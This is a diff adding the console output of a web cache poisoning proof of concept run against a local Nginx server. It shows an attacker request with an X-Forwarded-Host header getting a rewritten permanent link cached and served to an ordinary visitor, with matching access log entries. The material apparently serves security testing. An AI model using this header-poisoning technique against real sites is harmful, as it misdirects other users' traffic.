@@ -1,0 +1,62 @@
+$ ./scripts/poc_scenario_a.sh
+Scenario A: Web Cache Poisoning
+Target        : http://127.0.0.1:8088/
+Harmless host : campus-notices.example (reserved .example domain, never contacted)
+
+=== 0. Clear the Nginx cache ===
+Cache cleared: nginx restarted with an empty in-memory cache.
+
+=== 1. Normal visitor #1 (cold cache) ===
+Client          : normal-visitor-1
+HTTP status     : HTTP/1.1 200 OK
+X-Cache-Status  : MISS
+X-Rendered-At   : 2026-12-15 22:05:53 UTC
+Cache-Control   : public, max-age=300
+Permanent link  : http://127.0.0.1:8088/
+
+=== 2. Normal visitor #2 (warm cache) ===
+Client          : normal-visitor-2
+HTTP status     : HTTP/1.1 200 OK
+X-Cache-Status  : HIT
+X-Rendered-At   : 2026-12-15 22:05:53 UTC
+Cache-Control   : public, max-age=300
+Permanent link  : http://127.0.0.1:8088/
+
+=== 3. Clear the cache before the attack ===
+Cache cleared: nginx restarted with an empty in-memory cache.
+
+=== 4. Attacker sends one request with X-Forwarded-Host: campus-notices.example ===
+Client          : attacker-client
+HTTP status     : HTTP/1.1 200 OK
+X-Cache-Status  : MISS
+X-Rendered-At   : 2026-12-15 22:05:54 UTC
+Cache-Control   : public, max-age=300
+Permanent link  : http://campus-notices.example/
+
+=== 5. Independent visitor sends a normal request (no special headers) ===
+Client          : independent-visitor
+HTTP status     : HTTP/1.1 200 OK
+X-Cache-Status  : HIT
+X-Rendered-At   : 2026-12-15 22:05:54 UTC
+Cache-Control   : public, max-age=300
+Permanent link  : http://campus-notices.example/
+
+=== 6. Result ===
+POISONED: the independent visitor received the cached response created by the attacker.
+Legitimate permanent link : http://127.0.0.1:8088/
+Cached permanent link     : http://campus-notices.example/
+Cache status for visitor  : HIT
+Attacker render time      : 2026-12-15 22:05:54 UTC
+Visitor render time       : 2026-12-15 22:05:54 UTC
+
+=== 7. Nginx access log (real entries) ===
+2026-12-15T22:05:53+00:00 172.19.0.1 "GET / HTTP/1.1" 200 cache=MISS bytes=4318 rt=0.014 host="127.0.0.1" xfh="-" xff="-" ua="normal-visitor-1"
+2026-12-15T22:05:53+00:00 172.19.0.1 "GET / HTTP/1.1" 200 cache=HIT bytes=4318 rt=0.000 host="127.0.0.1" xfh="-" xff="-" ua="normal-visitor-2"
+2026-12-15T22:05:54+00:00 172.19.0.1 "GET / HTTP/1.1" 200 cache=MISS bytes=4326 rt=0.003 host="127.0.0.1" xfh="campus-notices.example" xff="-" ua="attacker-client"
+2026-12-15T22:05:54+00:00 172.19.0.1 "GET / HTTP/1.1" 200 cache=HIT bytes=4326 rt=0.000 host="127.0.0.1" xfh="-" xff="-" ua="independent-visitor"
+
+=== 8. Cleanup ===
+Cache cleared: nginx restarted with an empty in-memory cache.
+The cache was cleared again; the poisoned entry is no longer served.
+
+EXIT_CODE=0
